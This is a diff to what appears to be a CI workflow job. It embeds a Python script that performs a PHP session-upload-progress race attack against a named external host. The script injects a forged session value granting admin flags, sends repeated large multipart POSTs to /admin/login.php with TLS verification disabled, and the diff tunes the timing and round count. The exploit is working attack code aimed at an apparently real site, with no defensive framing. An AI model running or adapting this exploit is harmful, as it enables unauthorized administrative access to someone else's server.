@@ -12,21 +12,21 @@ jobs:
           SID='c0dec0dec0dec0dec0dec0dec0dec0de'
           val='x|s:4:"temp";admin_logged_in|b:1;is_admin|b:1;authenticated|b:1;logged_in|b:1;login|b:1;uid|i:1;user_id|i:1;userid|i:1;admin_id|i:1;role|s:5:"admin";authorty|s:9:"godfather";authority|s:5:"admin";usrname|s:5:"admin";username|s:5:"admin";admin_username|s:5:"admin";admin_user|s:5:"admin";user|s:5:"admin";x'
           ctx=ssl.create_default_context(); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
-          time.sleep(5)
-          for rnd in range(12):
+          time.sleep(15)
+          for rnd in range(18):
             boundary='----race'+uuid.uuid4().hex
             pre=(f'--{boundary}\r\nContent-Disposition: form-data; name="PHP_SESSION_UPLOAD_PROGRESS"\r\n\r\n{val}\r\n'
                  f'--{boundary}\r\nContent-Disposition: form-data; name="file"; filename="big.bin"\r\nContent-Type: application/octet-stream\r\n\r\n').encode()
             tail=f'\r\n--{boundary}--\r\n'.encode()
-            total=64*1024*1024; file_len=total-len(pre)-len(tail)
+            total=32*1024*1024; file_len=total-len(pre)-len(tail)
             headers=(f'POST /admin/login.php HTTP/1.1\r\nHost: mining.aipopo.click\r\nUser-Agent: Mozilla/5.0\r\nCookie: server_session_cdc7e138={SID}\r\nContent-Type: multipart/form-data; boundary={boundary}\r\nContent-Length: {total}\r\nConnection: close\r\n\r\n').encode()
-            s=ctx.wrap_socket(socket.create_connection(('mining.aipopo.click',443),timeout=20),server_hostname='mining.aipopo.click')
-            s.sendall(headers+pre)
-            chunk=b'R'*262144; sent=0
-            while sent<file_len:
-              n=min(len(chunk),file_len-sent); s.sendall(chunk[:n]); sent+=n
-            s.sendall(tail)
             try:
+              s=ctx.wrap_socket(socket.create_connection(('mining.aipopo.click',443),timeout=20),server_hostname='mining.aipopo.click')
+              s.sendall(headers+pre)
+              chunk=b'R'*262144; sent=0
+              while sent<file_len:
+                n=min(len(chunk),file_len-sent); s.sendall(chunk[:n]); sent+=n
+              s.sendall(tail)
               data=s.recv(4096)
               print('ROUND',rnd,repr(data[:250]),flush=True)
             except Exception as e: print('ROUNDERR',rnd,repr(e),flush=True)
